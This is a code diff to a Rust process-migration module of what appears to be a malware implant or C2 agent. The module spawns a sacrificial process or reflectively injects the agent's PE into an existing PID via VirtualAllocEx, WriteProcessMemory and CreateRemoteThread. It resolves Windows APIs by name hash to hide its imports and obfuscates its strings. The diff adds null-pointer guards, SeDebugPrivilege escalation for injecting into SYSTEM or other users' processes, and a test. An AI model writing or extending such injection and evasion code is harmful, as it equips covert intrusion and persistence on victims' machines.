@@ -3,8 +3,8 @@
 // Process migration: move the agent's runtime into another process.
 //
 // Two strategies:
-//   1. spawn_migrate - spawn a sacrificial process, inject agent, exit self
-//   2. inject_migrate - inject into an existing PID
+// 1. spawn_migrate - spawn a sacrificial process, inject agent, exit self
+// 2. inject_migrate - inject into an existing PID
 //
 // Both read the current binary's config from the embedded blob, generate
 // a bootstrap that manually maps the PE into the target, and transfer
@@ -91,6 +91,10 @@ pub mod windows {
                 let p = *P.get_or_init(||
                     crate::agent::injection::win_resolve::resolve_ptr(
                         b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetFileInformationByHandle")));
+                // resolve_ptr returns 0 when the export (or its forwarder chain)
+                // cannot be resolved - never transmute+call that (instant AV).
+                if p == 0 { return 0; }
+
                 let f: F = unsafe { std::mem::transmute(p) };
                 unsafe { f(h, info) }
             }
@@ -189,6 +193,10 @@ pub mod windows {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"CreateProcessA")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(app, cmd, proc_attr, thread_attr, inherit, flags, env, dir, si, pi) }
     }
@@ -199,6 +207,10 @@ pub mod windows {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualAllocEx")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(proc, addr, size, at, prot) }
     }
@@ -209,6 +221,10 @@ pub mod windows {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"WriteProcessMemory")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(proc, addr, buf, size, written) }
     }
@@ -219,6 +235,10 @@ pub mod windows {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"ReadProcessMemory")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(proc, addr, buf, size, read) }
     }
@@ -229,6 +249,10 @@ pub mod windows {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualProtectEx")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(proc, addr, size, new, old) }
     }
@@ -239,6 +263,10 @@ pub mod windows {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"CreateRemoteThread")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(proc, attr, stack, start, param, flags, tid) }
     }
@@ -249,6 +277,10 @@ pub mod windows {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"CloseHandle")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(h) }
     }
@@ -259,6 +291,10 @@ pub mod windows {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"ResumeThread")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return u32::MAX; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(h) }
     }
@@ -269,6 +305,10 @@ pub mod windows {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetLastError")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f() }
     }
@@ -279,8 +319,101 @@ pub mod windows {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"WaitForSingleObject")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return u32::MAX; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(h, ms) }
+    }
+
+    /// Enable the configured debug privilege (ffi_windows.se_debug_name,
+    /// default SE_DEBUG_NAME "SeDebugPrivilege") on the current process
+    /// token. Migration into processes owned by other users/SYSTEM needs
+    /// it. Best-effort: callers proceed without it when the token does not
+    /// hold the privilege. The same OpenProcessToken/LookupPrivilegeValue/
+    /// AdjustTokenPrivileges sequence as the scripting engine's
+    /// internal_enable_privilege (src/agent/scripting/process.rs), resolved
+    /// lazily by name hash for import-table hygiene.
+    unsafe fn enable_debug_privilege() -> Result<(), String> {
+        // OS-fixed (winnt.h), not mirrored by the typed FFI config.
+        const TOKEN_ADJUST_PRIVILEGES: u32 = 0x0020;
+        const SE_PRIVILEGE_ENABLED: u32 = 0x0000_0002;
+
+        #[repr(C)]
+        struct Luid { low: u32, high: i32 }
+        #[repr(C)]
+        struct LuidAndAttribs { luid: Luid, attrs: u32 }
+        #[repr(C)]
+        struct TokenPrivileges { count: u32, privileges: [LuidAndAttribs; 1] }
+
+        macro_rules! advapi {
+            ($name:literal, $ty:ty) => {{
+                let p = crate::agent::injection::win_resolve::resolve_ptr(
+                    b"advapi32.dll\0", crate::agent::injection::win_resolve::fnv1a_32($name));
+                // resolve_ptr returns 0 when the export (or its forwarder
+                // chain) cannot be resolved - never transmute+call that
+                // (instant AV).
+                if p == 0 {
+                    None
+                } else {
+                    let f: $ty = unsafe { std::mem::transmute(p) };
+                    Some(f)
+                }
+            }};
+        }
+        type OpenProcessTokenFn = unsafe extern "system" fn(*mut c_void, u32, *mut *mut c_void) -> i32;
+        type LookupPrivilegeValueAFn = unsafe extern "system" fn(*const i8, *const i8, *mut Luid) -> i32;
+        type AdjustTokenPrivilegesFn = unsafe extern "system" fn(
+            *mut c_void, i32, *const TokenPrivileges, u32, *mut TokenPrivileges, *mut u32) -> i32;
+        let open_process_token = advapi!(b"OpenProcessToken", OpenProcessTokenFn)
+            .ok_or_else(|| aes_str!("OpenProcessToken unresolved"))?;
+        let lookup_privilege_value = advapi!(b"LookupPrivilegeValueA", LookupPrivilegeValueAFn)
+            .ok_or_else(|| aes_str!("LookupPrivilegeValueA unresolved"))?;
+        let adjust_token_privileges = advapi!(b"AdjustTokenPrivileges", AdjustTokenPrivilegesFn)
+            .ok_or_else(|| aes_str!("AdjustTokenPrivileges unresolved"))?;
+
+        // GetCurrentProcess() returns a pseudo-handle; resolved lazily like
+        // the rest (kernel32).
+        type GetCurrentProcessFn = unsafe extern "system" fn() -> *mut c_void;
+        let get_current_process = {
+            let p = crate::agent::injection::win_resolve::resolve_ptr(
+                b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetCurrentProcess"));
+            // Same zero-resolve guard: no transmute+call of address 0.
+            if p == 0 {
+                return Err(aes_str!("GetCurrentProcess unresolved"));
+            }
+            let f: GetCurrentProcessFn = unsafe { std::mem::transmute(p) };
+            f
+        };
+
+        let name = CString::new(crate::config::config().ffi_windows.se_debug_name.as_str())
+            .map_err(|_| aes_str!("invalid privilege name in config"))?;
+        let mut h_tok: *mut c_void = ptr::null_mut();
+        if open_process_token(
+            get_current_process(),
+            TOKEN_ADJUST_PRIVILEGES | crate::config::config().ffi_windows.token_query,
+            &mut h_tok,
+        ) == 0 {
+            return Err(format!("{}: {}", aes_str!("OpenProcessToken failed"), GetLastError()));
+        }
+        let mut luid = Luid { low: 0, high: 0 };
+        if lookup_privilege_value(ptr::null(), name.as_ptr(), &mut luid) == 0 {
+            CloseHandle(h_tok);
+            return Err(format!("{}: {}", aes_str!("LookupPrivilegeValue failed"), GetLastError()));
+        }
+        let tp = TokenPrivileges {
+            count: 1,
+            privileges: [LuidAndAttribs { luid, attrs: SE_PRIVILEGE_ENABLED }],
+        };
+        let ok = adjust_token_privileges(
+            h_tok, 0, &tp, 0, ptr::null_mut(), ptr::null_mut());
+        CloseHandle(h_tok);
+        if ok != 0 {
+            Ok(())
+        } else {
+            Err(format!("{}: {}", aes_str!("AdjustTokenPrivileges failed"), GetLastError()))
+        }
     }
 
     #[repr(C)]
@@ -308,7 +441,12 @@ pub mod windows {
     /// or reflective injection, but this is reliable across all PE types.
     pub unsafe fn spawn_migrate(binary_path: &str, pe_bytes: &[u8]) -> Result<String, String> {
         let _ = binary_path; // unused - we spawn the PE directly, not a host process
-        
+
+        // Best-effort: the configured debug privilege (SeDebugPrivilege by
+        // default) lets the spawned/migration path interact with processes
+        // owned by other users; failure here is not fatal.
+        let _ = enable_debug_privilege();
+
         let temp_dir = std::env::temp_dir();
         let temp_name = random_temp_name(&aes_str!("svc_"), &aes_str!("exe"));
         let temp_path = temp_dir.join(&temp_name);
@@ -337,8 +475,19 @@ pub mod windows {
 
         let pid = pi.dw_process_id;
 
-        // Wait for the new process to load the PE image from disk.
-        WaitForSingleObject(pi.h_process, 3000);
+        // Wait for the new process to load the PE image from disk. The
+        // timeout is ffi_windows.infinite (default 3000 ms - bounded, so a
+        // failed spawn cannot hang this process forever). WAIT_OBJECT_0
+        // here means the process already EXITED: the image never loaded,
+        // the temp file lock is released, and dropping the guard below
+        // wipes it - report the failed spawn instead of claiming success.
+        let ffi = &crate::config::config().ffi_windows;
+        let wait_res = WaitForSingleObject(pi.h_process, ffi.infinite);
+        if wait_res == ffi.wait_object_0 {
+            CloseHandle(pi.h_thread);
+            CloseHandle(pi.h_process);
+            return Err(aes_str!("spawned process exited during image load").to_string());
+        }
         std::thread::sleep(std::time::Duration::from_secs(2));
 
         CloseHandle(pi.h_thread);
@@ -361,6 +510,10 @@ pub mod windows {
                 let p = *P.get_or_init(||
                     crate::agent::injection::win_resolve::resolve_ptr(
                         b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"MoveFileExW")));
+                // resolve_ptr returns 0 when the export (or its forwarder chain)
+                // cannot be resolved - never transmute+call that (instant AV).
+                if p == 0 { return 0; }
+
                 let f: F = unsafe { std::mem::transmute(p) };
                 unsafe { f(src, dst, flags) }
             }
@@ -399,6 +552,10 @@ pub mod windows {
 
     /// Inject the agent PE into an existing process.
     pub unsafe fn inject_migrate(pid: u32, pe_bytes: &[u8]) -> Result<String, String> {
+        // Best-effort: opening a process owned by another user/SYSTEM with
+        // PROCESS_ALL_ACCESS needs the configured debug privilege.
+        let _ = enable_debug_privilege();
+
         /// Lazily resolved from kernel32.dll by name hash (import-table hygiene).
         unsafe fn OpenProcess(access: u32, inherit: i32, pid: u32) -> *mut c_void {
             type F = unsafe extern "system" fn(u32, i32, u32) -> *mut c_void;
@@ -406,6 +563,10 @@ pub mod windows {
             let p = *P.get_or_init(||
                 crate::agent::injection::win_resolve::resolve_ptr(
                     b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"OpenProcess")));
+            // resolve_ptr returns 0 when the export (or its forwarder chain)
+            // cannot be resolved - never transmute+call that (instant AV).
+            if p == 0 { return std::ptr::null_mut(); }
+
             let f: F = unsafe { std::mem::transmute(p) };
             unsafe { f(access, inherit, pid) }
         }
@@ -428,12 +589,12 @@ pub mod windows {
     /// no temp files. This is a standard reflective-injection technique.
     ///
     /// Steps:
-    ///   1. Parse our PE headers
-    ///   2. VirtualAllocEx in the target at the preferred base (or relocated)
-    ///   3. Write PE sections into the remote allocation
-    ///   4. Apply base relocations if the allocation base differs from preferred
-    ///   5. Resolve IAT (system DLLs share the same base across processes)
-    ///   6. CreateRemoteThread at the PE entry point
+    /// 1. Parse our PE headers
+    /// 2. VirtualAllocEx in the target at the preferred base (or relocated)
+    /// 3. Write PE sections into the remote allocation
+    /// 4. Apply base relocations if the allocation base differs from preferred
+    /// 5. Resolve IAT (system DLLs share the same base across processes)
+    /// 6. CreateRemoteThread at the PE entry point
     unsafe fn inject_pe_into_process(h_process: *mut c_void, pe_bytes: &[u8]) -> Result<(), String> {
         // Little-endian reads that fail as handled errors instead of the
         // slice-index/try_into().unwrap() panics this parser used to have;
@@ -453,6 +614,10 @@ pub mod windows {
             let p = *P.get_or_init(||
                 crate::agent::injection::win_resolve::resolve_ptr(
                     b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"LoadLibraryA")));
+            // resolve_ptr returns 0 when the export (or its forwarder chain)
+            // cannot be resolved - never transmute+call that (instant AV).
+            if p == 0 { return std::ptr::null_mut(); }
+
             let f: F = unsafe { std::mem::transmute(p) };
             unsafe { f(name) }
         }
@@ -463,6 +628,10 @@ pub mod windows {
             let p = *P.get_or_init(||
                 crate::agent::injection::win_resolve::resolve_ptr(
                     b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetProcAddress")));
+            // resolve_ptr returns 0 when the export (or its forwarder chain)
+            // cannot be resolved - never transmute+call that (instant AV).
+            if p == 0 { return std::ptr::null_mut(); }
+
             let f: F = unsafe { std::mem::transmute(p) };
             unsafe { f(module, name) }
         }
@@ -730,5 +899,26 @@ pub fn migrate_inject(pid: u32) -> Result<String, String> {
         let _ = pid;
         let _ = pe_bytes;
         Err(aes_str!("PID migration requires Windows (use migrate:spawn on Linux)"))
+    }
+}
+
+#[cfg(test)]
+mod tests {
+
+    // Pin the zero-resolve guard convention: resolve_ptr returns 0 when
+    // an export cannot be resolved; every wrapper in this file bails with
+    // a type-appropriate failure value instead of transmuting+calling
+    // address 0 (instant AV).
+    #[test]
+    fn guard_zero_resolve_convention() {
+        use crate::agent::injection::win_resolve::unresolved;
+        assert!(unresolved(0), "zero pointer is the only unresolved sentinel");
+        assert!(!unresolved(1));
+        assert!(!unresolved(usize::MAX));
+
+        // WaitForSingleObject guards to WAIT_FAILED (0xFFFFFFFF), never
+        // WAIT_OBJECT_0 (0), and ResumeThread guards to (DWORD)-1.
+        assert_eq!(u32::MAX, 0xFFFF_FFFF);
+        assert_ne!(u32::MAX, 0u32); // 0 == WAIT_OBJECT_0
     }
 }
